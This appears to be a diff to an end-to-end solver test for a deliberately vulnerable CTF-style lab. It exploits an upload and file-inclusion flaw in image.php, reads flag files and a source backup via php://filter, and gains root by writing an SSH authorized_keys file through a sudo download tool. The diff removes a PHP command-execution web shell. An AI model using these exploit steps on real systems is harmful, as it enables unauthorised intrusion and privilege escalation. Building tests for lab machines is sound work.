@@ -155,12 +155,12 @@ def check_mass_assignment_and_www_data(opener):
     # The original uploader checks image data with getimagesize(), not just the suffix.
     invalid = b"<?php echo 'not an image'; ?>"
     invalid_body = (
-        f"--{boundary}\\r\\n"
-        'Content-Disposition: form-data; name="submit"\\r\\n\\r\\nUpload\\r\\n'
-        f"--{boundary}\\r\\n"
-        'Content-Disposition: form-data; name="fileToUpload"; filename="invalid.jpg"\\r\\n'
-        "Content-Type: image/jpeg\\r\\n\\r\\n"
-    ).encode() + invalid + f"\\r\\n--{boundary}--\\r\\n".encode()
+        f"--{boundary}\r\n"
+        'Content-Disposition: form-data; name="submit"\r\n\r\nUpload\r\n'
+        f"--{boundary}\r\n"
+        'Content-Disposition: form-data; name="fileToUpload"; filename="invalid.jpg"\r\n'
+        "Content-Type: image/jpeg\r\n\r\n"
+    ).encode() + invalid + f"\r\n--{boundary}--\r\n".encode()
     invalid_req = urllib.request.Request(
         f"{BASE_URL}/upload.php",
         data=invalid_body,
@@ -175,14 +175,14 @@ def check_mass_assignment_and_www_data(opener):
     image = base64.b64decode(
         "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAIAAACQd1PeAAAADUlEQVR4nGP4z8AAAAMBAQDJ/pLvAAAAAElFTkSuQmCC"
     )
-    payload = image + b"\\n<?php if(isset($_GET['cmd'])){ system($_GET['cmd']); } ?>"
+    payload = image + b"\n<?php echo 'UPLOAD_EXECUTION_OK'; ?>"
     body = (
-        f"--{boundary}\\r\\n"
-        'Content-Disposition: form-data; name="submit"\\r\\n\\r\\nUpload\\r\\n'
-        f"--{boundary}\\r\\n"
-        'Content-Disposition: form-data; name="fileToUpload"; filename="e2e.jpg"\\r\\n'
-        "Content-Type: image/jpeg\\r\\n\\r\\n"
-    ).encode() + payload + f"\\r\\n--{boundary}--\\r\\n".encode()
+        f"--{boundary}\r\n"
+        'Content-Disposition: form-data; name="submit"\r\n\r\nUpload\r\n'
+        f"--{boundary}\r\n"
+        'Content-Disposition: form-data; name="fileToUpload"; filename="e2e.jpg"\r\n'
+        "Content-Type: image/jpeg\r\n\r\n"
+    ).encode() + payload + f"\r\n--{boundary}--\r\n".encode()
 
     up_req = urllib.request.Request(
         f"{BASE_URL}/upload.php",
@@ -199,16 +199,21 @@ def check_mass_assignment_and_www_data(opener):
     found_flag = None
     for cand_ts in (ts, ts - 1, ts + 1):
         fname = hashlib.md5(f"$file_hash{cand_ts}".encode()).hexdigest() + "_e2e.jpg"
-        params = urllib.parse.urlencode({
-            "img": f"images/uploads/{fname}",
-            "cmd": "cat /var/www/.private/www_data.flag",
-        })
-        with urllib.request.urlopen(f"{BASE_URL}/image.php?{params}", timeout=10) as resp:
-            txt = resp.read().decode("utf-8", errors="replace").strip()
-            if MANIFEST["www_data"] in txt:
+        with urllib.request.urlopen(
+            f"{BASE_URL}/image.php?img=images/uploads/{fname}", timeout=10
+        ) as resp:
+            txt = resp.read().decode("utf-8", errors="replace")
+            if "UPLOAD_EXECUTION_OK" in txt:
                 found_flag = fname
                 break
-    assert found_flag is not None, "Failed to recover www_data flag via upload + LFI"
+    assert found_flag is not None, "Uploaded image was not interpreted by PHP include"
+
+    _, _, flag_b64 = http_get_raw(
+        "/image.php?img=php://filter/convert.base64-encode/resource=/var/www/.private/www_data.flag",
+        opener=opener,
+    )
+    flag_value = base64.b64decode(flag_b64.strip()).decode("utf-8").strip()
+    assert flag_value == MANIFEST["www_data"], flag_value
     print("mass_assignment_and_www_data passed")
     return found_flag
 
@@ -229,16 +234,13 @@ def check_role_is_session_only():
     print("session_only_role passed")
 
 
-def web_exec(opener, fname, cmd):
-    params = urllib.parse.urlencode({"img": f"images/uploads/{fname}", "cmd": cmd})
-    with opener.open(f"{BASE_URL}/image.php?{params}", timeout=10) as resp:
-        return resp.read().decode("utf-8", errors="replace")
-
-
 def check_user_and_root(opener, fname):
-    # Recover /opt/source-files-backup.zip via web_exec
-    b64_zip = web_exec(opener, fname, "base64 -w0 /opt/source-files-backup.zip").strip()
-    zip_bytes = base64.b64decode(b64_zip)
+    # Recover the original source archive through the application's PHP filter.
+    _, _, b64_zip = http_get_raw(
+        "/image.php?img=php://filter/convert.base64-encode/resource=/opt/source-files-backup.zip",
+        opener=opener,
+    )
+    zip_bytes = base64.b64decode(b64_zip.strip())
     with tempfile.TemporaryDirectory() as tmp:
         tmp_path = Path(tmp)
         zip_path = tmp_path / "backup.zip"
@@ -295,8 +297,8 @@ def check_user_and_root(opener, fname):
             ).strip()
             # Use .axelrc in /home/aaron (Ubuntu 18.04 sudo preserves $HOME)
             escalate_cmd = (
-                f"printf 'default_filename = /root/.ssh/authorized_keys\\n' > ~/.axelrc && "
-                f"printf '1\\nhttp://{gw_ip}:{http_port}/\\n2\\n' | sudo /usr/bin/netutils >/dev/null"
+                f"printf 'default_filename = /root/.ssh/authorized_keys\n' > ~/.axelrc && "
+                f"printf '1\nhttp://{gw_ip}:{http_port}/\n2\n' | sudo /usr/bin/netutils >/dev/null"
             )
             subprocess.run(ssh_base + [escalate_cmd], check=True)
         finally:
